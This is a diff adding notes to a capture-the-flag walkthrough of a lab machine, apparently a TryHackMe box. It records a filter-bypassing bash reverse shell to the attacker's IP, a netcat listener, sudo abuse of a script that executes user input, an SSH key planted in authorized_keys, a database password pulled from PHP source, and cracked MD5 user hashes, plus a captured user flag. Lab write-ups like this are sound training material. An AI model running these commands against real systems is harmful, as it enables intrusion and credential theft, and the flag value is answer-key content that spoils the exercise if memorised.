@@ -36,7 +36,7 @@ Attack Machine: Kali VM on host machine with OpenVPN profile
 
 
 Q: User Flag
-A: 
+A: {USER-FLAG: e8vpd3323cfvlp0qpxxx9qtr5iq37oww}
 
 ## Since we have anonymous ftp login, let's just see what exists there.
 # ftp anonymous@10.146.184.122
@@ -68,8 +68,120 @@ A:
 ## www-data
 
 ## Tried to create a reverse shell for ease and got jump scared by a "ARE YOU A HACKER??" page LOL, guess we'll stay in the webpage
+## Tried to just cat /etc/passwd and got the same thing...now the note.txt makes sense.  We need to get around filters.
+## Ok, I want the reverse shell, let's bypass those nasty filters
 
+## On Kali
+# nc -lvnp 4444
+
+## On webpage
+# b''ash -c 'bash -i >& /dev/tcp/192.168.138.43/4444 0>&1'
+
+## On Kali
+# python3 -c 'import pty; pty.spawn("/bin/bash")'
+
+# www-data@ip-10-146-184-122:/var/www$ cat /etc/passwd | grep /bin/bash
+## cat /etc/passwd | grep /bin/bash
+## root:x:0:0:root:/root:/bin/bash
+## aurick:x:1000:1000:Anurodh:/home/aurick:/bin/bash
+## apaar:x:1001:1001:,,,:/home/apaar:/bin/bash
+## anurodh:x:1002:1002:,,,:/home/anurodh:/bin/bash
+## ubuntu:x:1003:1004:Ubuntu:/home/ubuntu:/bin/bash
+
+## Checking each of their home directories does not prove useless except for apaar.
+## There is a local.txt file, but we do not have permissions on it.
+
+# sudo -l
+## User www-data may run the following commands on ip-10-146-184-122:
+##     (apaar : ALL) NOPASSWD: /home/apaar/.helpline.sh
+## Alright, so we can run that command with sudo AS apaar, but what does it even do?
+
+# cat /home/apaar/.helpline.sh
+## #!/bin/bash
+## echo
+## echo "Welcome to helpdesk. Feel free to talk to anyone at any time!"
+## echo## 
+## 
+## read -p "Enter the person whom you want to talk with: " person
+## 
+## read -p "Hello user! I am $person,  Please enter your message: " msg
+## 
+## $msg 2>/dev/null
+## 
+## echo "Thank you for your precious time!"
+
+## So when we get to input msg, we can just run whatever we want, let's make ANOTHER SHELL
+
+# sudo -u apaar /home/apaar/.helpline.sh
+# anyone
+# /bin/bash
+# python3 -c 'import pty; pty.spawn("/bin/bash")'
+
+## I've been in the /home/apaar/ directory this whole time btw, in case it doesn't make sense
+# cat local.txt
 
 
 Q: Root Flag
 A: 
+
+## Now that we can edit the /.ssh/authorized_keys files, let's create our own key pair so we can get in au-natual.
+
+## On kali machine
+# ssh-keygen -t ed25519 -f ./chill
+# chmod 600 ./chill
+
+## Back in the reverse shell
+# echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAICqxxptHJgfdp73RHOTTHAltoSswVpDEaEvtDhSwtbnj kali@kali' >> .ssh/authorized_keys
+
+## Kali
+# ssh -i chill apaar@10.146.184.122
+
+## yay, a real TTY
+
+## Nothing left to check in the /home/ directories, let's go back to the /var/www/ directory and see what we can find.
+# cd /var/www/
+# ls files
+# cat account.php
+## class Account
+## {
+##         public function __construct($con)
+##         {
+##                 $this->con = $con;
+##         }
+##         public function login($un,$pw)
+##         {
+##                 $pw = hash("md5",$pw);
+##                 $query = $this->con->prepare("SELECT * FROM users WHERE username='$un' AND password='$pw'");
+##                 $query->execute();
+##                 if($query->rowCount() >= 1)
+##                 {
+##                         return true;
+##                 }?>
+##                 <h1 style="color:red";>Invalid username or password</h1>
+##         <?php }
+## }
+
+## So we're looking for the $con connector to the database, we'll need a fancy grep command for it.  Messed with a few, this worked:
+# grep -rniE "new PDO|mysqli_connect|dbname|DB_PASSWORD|->prepare" /var/www 2>/dev/null
+## /var/www/files/account.php:12:          $query = $this->con->prepare("SELECT * FROM users WHERE username='$un' AND password='$pw'");
+## /var/www/files/index.php:12:                    $con = new PDO("mysql:dbname=webportal;host=localhost","root","!@m+her00+@db");
+
+# mysql -u root -p'!@m+her00+@db'
+# show databases;
+## From out earlier grep, let's peek at the webportal DB.
+# use webportal
+# show tables;
+# select * from users;
+## +----+-----------+----------+-----------+----------------------------------+
+## | id | firstname | lastname | username  | password                         |
+## +----+-----------+----------+-----------+----------------------------------+
+## |  1 | Anurodh   | Acharya  | Aurick    | 7e53614ced3640d5de23f111806cc4fd |
+## |  2 | Apaar     | Dahal    | cullapaar | 686216240e5af30df0501e53c789a649 |
+## +----+-----------+----------+-----------+----------------------------------+
+
+## Taking these bad boys to crackstation for a quick md5 crack
+
+## Apaar = dontaskdonttell
+## Anurodh = masterpassword
+
+## Anurodh is aurick who I believe is a full sudoer, let's try logging in, hopefully he reuses his passwords.
